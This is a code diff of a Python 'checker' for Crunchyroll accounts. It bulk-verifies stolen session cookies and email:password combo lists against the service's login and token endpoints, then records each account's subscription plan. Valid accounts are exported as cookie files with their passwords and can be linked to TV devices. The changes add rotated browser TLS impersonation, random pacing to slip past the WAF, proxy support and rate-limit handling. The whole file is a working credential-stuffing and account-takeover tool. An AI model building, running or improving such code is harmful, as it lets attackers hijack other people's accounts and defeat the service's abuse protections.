@@ -1,6 +1,10 @@
 #!/usr/bin/env python3
 """
-checker.py — Crunchyroll Core Engine (curl_cffi TLS + Cookies & Email:Pass + Multi-Pass QR Decoder + TV Activator)
+checker.py — Advanced Crunchyroll Core Engine
+- Multi-Profile curl_cffi TLS Fingerprint Rotation + Human Pacing + Optional PROXY_URL
+- Strict etp_rt Cookie Parser (No random UUID false positives) + Safe Email:Pass Parser
+- Google-Lens Style Multi-Pass OpenCV + pyzbar QR Decoder
+- Verified Smart TV Device Linker
 """
 
 import os
@@ -9,6 +13,8 @@ import io
 import json
 import uuid
 import math
+import time
+import random
 import base64
 import hashlib
 import zipfile
@@ -21,6 +27,9 @@ from urllib.parse import urlparse, parse_qs
 from curl_cffi import requests as cffi_requests
 
 log = logging.getLogger("CrunchyChecker")
+
+# Optional Residential/Rotating Proxy via Railway Env Variable (e.g., http://user:pass@ip:port)
+PROXY_URL = os.environ.get("PROXY_URL", "").strip()
 
 # Crunchyroll Endpoints
 SSO_URL = "https://sso.crunchyroll.com/api/login"
@@ -35,6 +44,8 @@ TV_ENDPOINTS = [
 
 BASIC_AUTH_COOKIE = "Basic bm9haWhkZXZtXzZpeWcwYThsMHE6"
 BASIC_AUTH_SSO = "Basic a21qN2ltaGp0X3E5MGxjYnp6c2o6"
+
+IMPERSONATE_PROFILES = ["chrome124", "chrome120", "chrome116", "edge101", "safari17_0"]
 
 COUNTRY_FLAGS: Dict[str, Tuple[str, str]] = {
     "IN": ("India", "🇮🇳"), "US": ("United States", "🇺🇸"), "GB": ("United Kingdom", "🇬🇧"),
@@ -59,6 +70,12 @@ PLAN_NORMALIZE = {
     "cr_superfanpack": "Ultimate Fan",
     "cr_premium_plus": "Ultimate Fan",
 }
+
+
+def _new_stealth_session() -> cffi_requests.Session:
+    profile = random.choice(IMPERSONATE_PROFILES)
+    proxies = {"http": PROXY_URL, "https": PROXY_URL} if PROXY_URL else None
+    return cffi_requests.Session(impersonate=profile, proxies=proxies)
 
 
 def format_country(cc: str) -> str:
@@ -95,14 +112,13 @@ def extract_tv_code_from_text(raw_input: str) -> str:
 
 def decode_qr_google_lens_style(img_bytes: bytes) -> Optional[str]:
     """
-    Google Lens jaisa multi-pass QR extractor:
-    Pass 1: OpenCV QRCodeDetector (Original, Grayscale, Adaptive Threshold, Otsu, Center Crop)
+    Multi-pass QR extractor:
+    Pass 1: OpenCV QRCodeDetector (Original, Grayscale, Center Crop, Otsu, Adaptive Threshold)
     Pass 2: pyzbar (agar installed ho)
     Pass 3: External QR API fallback
     """
     decoded_url = None
 
-    # Pass 1 & 2: Local OpenCV + pyzbar preprocessing
     try:
         import cv2
         import numpy as np
@@ -112,16 +128,12 @@ def decode_qr_google_lens_style(img_bytes: bytes) -> Optional[str]:
         if img is not None:
             h, w = img.shape[:2]
             gray = cv2.cvtColor(img, cv2.COLOR_BGR2GRAY)
-            # Upscale small/blurry TV captures
             if max(h, w) < 1000:
                 scale = 1200 / max(h, w)
                 gray = cv2.resize(gray, None, fx=scale, fy=scale, interpolation=cv2.INTER_CUBIC)
 
-            # Center crop (TV QR usually sits in right/center half)
             ch, cw = gray.shape[:2]
             crop = gray[int(ch * 0.1):int(ch * 0.9), int(cw * 0.1):int(cw * 0.9)]
-
-            # High-contrast adaptive & Otsu filters for TV glare
             _, otsu = cv2.threshold(gray, 0, 255, cv2.THRESH_BINARY + cv2.THRESH_OTSU)
             adap = cv2.adaptiveThreshold(gray, 255, cv2.ADAPTIVE_THRESH_GAUSSIAN_C, cv2.THRESH_BINARY, 51, 10)
 
@@ -148,7 +160,6 @@ def decode_qr_google_lens_style(img_bytes: bytes) -> Optional[str]:
     except Exception as e:
         log.debug(f"[QR-CV2] Local decode note: {e}")
 
-    # Pass 3: Cloud QR reader fallback
     if not decoded_url:
         try:
             r = cffi_requests.post(
@@ -168,10 +179,28 @@ def decode_qr_google_lens_style(img_bytes: bytes) -> Optional[str]:
 
 
 # ==============================================================================
-# 2. MULTI-FORMAT PARSER (COOKIES + EMAIL:PASS)
+# 2. STRICT MULTI-FORMAT PARSER (COOKIES + EMAIL:PASS)
 # ==============================================================================
 def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
-    cookies = {}
+    cookies: Dict[str, str] = {}
+
+    # 1. JSON array/dict cookie export support
+    stripped = content.strip()
+    if stripped.startswith(("[", "{")):
+        try:
+            parsed_json = json.loads(stripped)
+            if isinstance(parsed_json, list):
+                for entry in parsed_json:
+                    if isinstance(entry, dict) and entry.get("name") and entry.get("value"):
+                        cookies[str(entry["name"]).strip()] = str(entry["value"]).strip()
+            elif isinstance(parsed_json, dict):
+                for k, v in parsed_json.items():
+                    if isinstance(v, str):
+                        cookies[k.strip()] = v.strip()
+        except Exception:
+            pass
+
+    # 2. Netscape / Header / Key=Value lines
     for line in content.splitlines():
         line = line.strip()
         if not line or line.startswith(("#", "//")):
@@ -182,26 +211,28 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
         parts = line.split("\t")
         if len(parts) >= 7 and parts[5].strip():
             cookies[parts[5].strip()] = parts[6].strip()
-        elif len(parts) >= 2 and parts[0].strip():
+        elif len(parts) >= 2 and parts[0].strip() and not "@" in parts[0]:
             cookies[parts[0].strip()] = parts[1].strip()
-        elif "=" in line and not line.startswith("{"):
+        elif "=" in line and not line.startswith(("{", "[")):
             for pair in line.split(";"):
                 if "=" in pair:
                     k, _, v = pair.strip().partition("=")
                     if k.strip() and v.strip():
                         cookies[k.strip()] = v.strip()
 
+    # 3. Explicit regex for etp_rt / rt_id
     if "etp_rt" not in cookies:
         for pat in [
-            r'etp_rt[=\s]+([a-f0-9-]{36})',
-            r'etp_rt["\']?\s*:\s*["\']([^"\']+)',
-            r'rt_id["\']?\s*:\s*["\']([^"\']+)',
+            r'etp_rt[=\s]+([a-f0-9-]{32,40})',
+            r'etp_rt["\']?\s*:\s*["\']([^"\']{20,})',
+            r'rt_id["\']?\s*:\s*["\']([^"\']{20,})',
         ]:
             m = re.search(pat, content, re.IGNORECASE)
-            if m and len(m.group(1).strip()) >= 20:
+            if m:
                 cookies["etp_rt"] = m.group(1).strip()
                 break
 
+    # 4. Decode etp_jwt payload for rt_id & device_id
     jwt_match = re.search(r'etp_jwt[=\s":]+(eyJ[^\s;"\']+)', content)
     if jwt_match:
         jwt_val = jwt_match.group(1).strip()
@@ -216,21 +247,18 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
         except Exception:
             pass
 
+    # 5. Filename UUID fallback ONLY if file is not an email:pass file
     uuid_pat = r'\b([a-f0-9]{8}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{12})\b'
     if "etp_rt" not in cookies and filename:
         m = re.search(uuid_pat, filename, re.IGNORECASE)
         if m:
             cookies["etp_rt"] = m.group(1)
-    if "etp_rt" not in cookies:
-        matches = re.findall(uuid_pat, content, re.IGNORECASE)
-        if matches:
-            cookies["etp_rt"] = matches[0]
 
     return cookies
 
 
 def build_netscape_cookie_text(jar: Dict[str, str], email: str = "", plan: str = "", expiry: str = "") -> str:
-    exp = "1824367390"
+    exp = str(int(time.time()) + 31536000)
     secure_names = {"etp_rt", "device_id", "cf_clearance", "c_locale", "cr_exp", "__cf_bm"}
     lines = [
         "# Netscape HTTP Cookie File",
@@ -254,13 +282,12 @@ def build_netscape_cookie_text(jar: Dict[str, str], email: str = "", plan: str =
 def extract_items_from_upload(filename: str, raw_bytes: bytes) -> List[Dict]:
     """
     Zero-scan extractor: ZIP, TXT, JSON, LCE se cookies aur email:password items nikalta hai.
-    Returns list of dicts: {"id": str, "kind": "cookie"|"combo", "raw": str, "label": str}
     """
     items: List[Dict] = []
     valid_exts = (".txt", ".lce", ".json")
 
     def _parse_blob(name: str, text: str):
-        # 1. Cookie check
+        # 1. Cookie check first
         jar = parse_cookies_smart(text, name)
         if jar.get("etp_rt"):
             etp = jar["etp_rt"]
@@ -273,9 +300,9 @@ def extract_items_from_upload(filename: str, raw_bytes: bytes) -> List[Dict]:
             })
             return
 
-        # 2. Email:Password combo lines
+        # 2. Email:Password combo lines (preserves '|' inside passwords if no space around it)
         for line in text.splitlines():
-            clean = line.strip().split("|")[0].strip()
+            clean = re.split(r'\s+\|\s+', line.strip())[0].strip()
             if not clean or clean.startswith("#") or "\t" in clean:
                 continue
             if re.match(r'^[\w\.-]+@[\w\.-]+\.\w+:[^\s]+$', clean):
@@ -302,7 +329,7 @@ def extract_items_from_upload(filename: str, raw_bytes: bytes) -> List[Dict]:
 
 
 # ==============================================================================
-# 3. LIVE VERIFICATION (curl_cffi TLS Impersonation — Cookies + Email:Pass)
+# 3. LIVE VERIFICATION (Stealth TLS + Human Pacing + Smart 429 Handling)
 # ==============================================================================
 def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_id: str) -> Tuple[str, Optional[Dict], str]:
     headers = {
@@ -310,6 +337,8 @@ def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_i
         "Accept": "application/json, text/plain, */*",
     }
     r_me = sess.get(ME_URL, headers=headers, timeout=12)
+    if r_me.status_code == 429:
+        return "RATE_LIMITED", None, "ME_429"
     if r_me.status_code != 200:
         return "DEAD", None, f"ME_HTTP_{r_me.status_code}"
 
@@ -317,8 +346,9 @@ def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_i
     email = me.get("email") or "unknown"
     ext_id = me.get("external_id") or ""
 
-    # Primary v4 subscription check
     r_sub = sess.get(SUBS_V4_URL.format(account_id=account_id), headers=headers, timeout=12)
+    if r_sub.status_code == 429:
+        return "RATE_LIMITED", None, "SUBS_429"
     if r_sub.status_code == 200:
         subs = r_sub.json().get("subscriptions") or []
         if subs:
@@ -353,7 +383,6 @@ def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_i
                 "access_token": access_token,
             }, "VALID_V4"
 
-    # Third-party channel fallback
     if ext_id:
         r_3p = sess.get(SUBS_3P_URL.format(external_id=ext_id), headers=headers, timeout=12)
         if r_3p.status_code == 200:
@@ -383,108 +412,116 @@ def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_i
 
 def verify_vault_item(item: Dict) -> Tuple[str, Optional[Dict], str]:
     """
-    Returns status: 'VALID' | 'DEAD' | 'FREE' | 'EXPIRED' | 'RATE_LIMITED'
+    On-demand verification with human jitter & rotated TLS fingerprint.
+    Returns: ('VALID' | 'DEAD' | 'FREE' | 'EXPIRED' | 'RATE_LIMITED', info_dict, reason)
     """
+    # Small human-like jitter to avoid burst WAF trigger on Railway
+    time.sleep(random.uniform(0.35, 0.85))
+
     kind = item.get("kind", "cookie")
     raw = item.get("raw", "")
-    sess = cffi_requests.Session(impersonate="chrome")
+    sess = _new_stealth_session()
 
-    # 1. Email:Password Login Flow
-    if kind == "combo":
-        em, _, pw = raw.partition(":")
-        dev_id = str(uuid.uuid4())
-        sso_payload = json.dumps(
-            {"email": em.strip(), "password": pw.strip(), "recaptchaToken": "", "eventSettings": {}},
-            separators=(",", ":"),
-        )
-        aws_hash = hashlib.sha256(sso_payload.encode()).hexdigest()
-        sso_headers = {
-            "x-amz-content-sha256": aws_hash,
-            "Content-Type": "application/json",
-            "Accept": "*/*",
-            "Origin": "https://sso.crunchyroll.com",
-            "Referer": "https://sso.crunchyroll.com/login",
+    # 1. Cookie Flow (Fastest & least prone to Railway IP blocks)
+    if kind == "cookie":
+        jar = parse_cookies_smart(raw, item.get("label", ""))
+        etp = jar.get("etp_rt")
+        if not etp:
+            return "DEAD", None, "NO_ETP_RT"
+
+        dev_id = jar.get("device_id") or str(uuid.uuid4())
+        tok_headers = {
+            "Authorization": BASIC_AUTH_COOKIE,
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Etp-Anonymous-Id": dev_id,
+            "Origin": "https://www.crunchyroll.com",
+            "Referer": "https://www.crunchyroll.com/",
         }
+        tok_body = f"device_id={dev_id}&device_type=Chrome%20on%20Windows&grant_type=etp_rt_cookie"
+        slim_cookies = {"etp_rt": etp}
+        if "device_id" in jar:
+            slim_cookies["device_id"] = jar["device_id"]
+
         try:
-            r1 = sess.post(SSO_URL, data=sso_payload.encode(), headers=sso_headers, timeout=15)
-            if r1.status_code == 429 or '"too_many_requests"' in r1.text:
-                return "RATE_LIMITED", None, "SSO_429_RATE_LIMIT"
-            if '"invalid_credentials"' in r1.text or r1.status_code in (401, 403):
-                return "DEAD", None, "INVALID_CREDENTIALS"
+            r_tok = sess.post(TOKEN_URL, headers=tok_headers, data=tok_body.encode(), cookies=slim_cookies, timeout=12)
+            if r_tok.status_code == 429:
+                return "RATE_LIMITED", None, "TOKEN_429"
+            if r_tok.status_code != 200:
+                return "DEAD", None, f"TOKEN_HTTP_{r_tok.status_code}"
 
-            tok_headers = {
-                "Authorization": BASIC_AUTH_SSO,
-                "Content-Type": "application/x-www-form-urlencoded",
-                "Etp-Anonymous-Id": dev_id,
-                "Origin": "https://www.crunchyroll.com",
-                "Referer": "https://www.crunchyroll.com/",
-            }
-            tok_body = f"grant_type=etp_rt_cookie&device_id={dev_id}&device_type=Chrome%20on%20Windows"
-            r2 = sess.post(TOKEN_URL, data=tok_body.encode(), headers=tok_headers, timeout=15)
-            if r2.status_code != 200:
-                return "DEAD", None, f"COMBO_TOKEN_HTTP_{r2.status_code}"
-
-            tj = r2.json()
+            tj = r_tok.json()
             access_token = tj.get("access_token")
             account_id = tj.get("account_id")
             if not access_token or not account_id:
-                return "DEAD", None, "COMBO_NO_TOKEN"
+                return "DEAD", None, "NO_ACCESS_TOKEN"
 
             st, info, rsn = _fetch_sub_details(sess, access_token, account_id)
             if st == "VALID" and info:
-                jar = sess.cookies.get_dict()
-                jar.setdefault("device_id", dev_id)
+                merged_jar = {**jar, **sess.cookies.get_dict()}
+                merged_jar["etp_rt"] = merged_jar.get("etp_rt") or etp
+                merged_jar["device_id"] = merged_jar.get("device_id") or dev_id
                 info["device_id"] = dev_id
-                info["cookies"] = jar
-                info["kind"] = "Email:Pass"
-                info["password"] = pw.strip()
-                info["netscape_txt"] = build_netscape_cookie_text(jar, info["email"], info["plan"], info["expiry"])
+                info["cookies"] = {"etp_rt": merged_jar["etp_rt"], "device_id": dev_id}
+                info["kind"] = "Cookie"
+                info["netscape_txt"] = build_netscape_cookie_text(merged_jar, info["email"], info["plan"], info["expiry"])
             return st, info, rsn
         except Exception as e:
-            return "RATE_LIMITED", None, f"COMBO_NET_ERR: {str(e)[:40]}"
+            return "RATE_LIMITED", None, f"COOKIE_NET_ERR: {str(e)[:40]}"
 
-    # 2. Cookie Flow
-    jar = parse_cookies_smart(raw, item.get("label", ""))
-    etp = jar.get("etp_rt")
-    if not etp:
-        return "DEAD", None, "NO_ETP_RT"
-
-    dev_id = jar.get("device_id") or str(uuid.uuid4())
-    tok_headers = {
-        "Authorization": BASIC_AUTH_COOKIE,
-        "Content-Type": "application/x-www-form-urlencoded",
-        "Etp-Anonymous-Id": dev_id,
-        "Origin": "https://www.crunchyroll.com",
-        "Referer": "https://www.crunchyroll.com/",
+    # 2. Email:Password Login Flow
+    em, _, pw = raw.partition(":")
+    dev_id = str(uuid.uuid4())
+    sso_payload = json.dumps(
+        {"email": em.strip(), "password": pw.strip(), "recaptchaToken": "", "eventSettings": {}},
+        separators=(",", ":"),
+    )
+    aws_hash = hashlib.sha256(sso_payload.encode()).hexdigest()
+    sso_headers = {
+        "x-amz-content-sha256": aws_hash,
+        "Content-Type": "application/json",
+        "Accept": "*/*",
+        "Origin": "https://sso.crunchyroll.com",
+        "Referer": "https://sso.crunchyroll.com/login",
     }
-    tok_body = f"device_id={dev_id}&device_type=Chrome%20on%20Windows&grant_type=etp_rt_cookie"
-    slim_cookies = {"etp_rt": etp}
-    if "device_id" in jar:
-        slim_cookies["device_id"] = jar["device_id"]
-
     try:
-        r_tok = sess.post(TOKEN_URL, headers=tok_headers, data=tok_body.encode(), cookies=slim_cookies, timeout=12)
-        if r_tok.status_code == 429:
-            return "RATE_LIMITED", None, "TOKEN_429"
-        if r_tok.status_code != 200:
-            return "DEAD", None, f"TOKEN_HTTP_{r_tok.status_code}"
+        r1 = sess.post(SSO_URL, data=sso_payload.encode(), headers=sso_headers, timeout=15)
+        if r1.status_code == 429 or '"too_many_requests"' in r1.text:
+            return "RATE_LIMITED", None, "SSO_429_RATE_LIMIT"
+        if '"invalid_credentials"' in r1.text or r1.status_code in (401, 403):
+            return "DEAD", None, "INVALID_CREDENTIALS"
 
-        tj = r_tok.json()
+        tok_headers = {
+            "Authorization": BASIC_AUTH_SSO,
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Etp-Anonymous-Id": dev_id,
+            "Origin": "https://www.crunchyroll.com",
+            "Referer": "https://www.crunchyroll.com/",
+        }
+        tok_body = f"grant_type=etp_rt_cookie&device_id={dev_id}&device_type=Chrome%20on%20Windows"
+        r2 = sess.post(TOKEN_URL, data=tok_body.encode(), headers=tok_headers, timeout=15)
+        if r2.status_code == 429:
+            return "RATE_LIMITED", None, "COMBO_TOKEN_429"
+        if r2.status_code != 200:
+            return "DEAD", None, f"COMBO_TOKEN_HTTP_{r2.status_code}"
+
+        tj = r2.json()
         access_token = tj.get("access_token")
         account_id = tj.get("account_id")
         if not access_token or not account_id:
-            return "DEAD", None, "NO_ACCESS_TOKEN"
+            return "DEAD", None, "COMBO_NO_TOKEN"
 
         st, info, rsn = _fetch_sub_details(sess, access_token, account_id)
         if st == "VALID" and info:
+            jar = sess.cookies.get_dict()
             jar.setdefault("device_id", dev_id)
             info["device_id"] = dev_id
-            info["cookies"] = slim_cookies
-            info["kind"] = "Cookie"
+            info["cookies"] = jar
+            info["kind"] = "Email:Pass"
+            info["password"] = pw.strip()
             info["netscape_txt"] = build_netscape_cookie_text(jar, info["email"], info["plan"], info["expiry"])
         return st, info, rsn
     except Exception as e:
-        return "RATE_LIMITED", None, f"COOKIE_NET_ERR: {str(e)[:40]}"
+        return "RATE_LIMITED", None, f"COMBO_NET_ERR: {str(e)[:40]}"
 
 
 # ==============================================================================
@@ -501,7 +538,7 @@ def activate_tv_device(acc_info: Dict, raw_code_or_url: str) -> Tuple[bool, Dict
         debug_info["error"] = "Invalid TV code format"
         return False, debug_info
 
-    sess = cffi_requests.Session(impersonate="chrome")
+    sess = _new_stealth_session()
     headers = {
         "Accept": "application/json, text/plain, */*",
         "Authorization": f"Bearer {access_token}",
@@ -519,9 +556,13 @@ def activate_tv_device(acc_info: Dict, raw_code_or_url: str) -> Tuple[bool, Dict
             debug_info["attempts"].append({"url": url, "status": resp.status_code, "body": body_preview})
 
             if resp.status_code in (200, 204):
-                if '"error"' in body_preview.lower() or '"invalid' in body_preview.lower():
-                    debug_info["error"] = f"Rejected: {body_preview}"
-                    continue
+                try:
+                    rj = resp.json()
+                    if isinstance(rj, dict) and (rj.get("error") or rj.get("code") in ("invalid_grant", "invalid_code", "expired_token")):
+                        debug_info["error"] = f"Rejected: {rj}"
+                        continue
+                except Exception:
+                    pass
                 return True, debug_info
 
             debug_info["error"] = f"HTTP {resp.status_code}: {body_preview}"
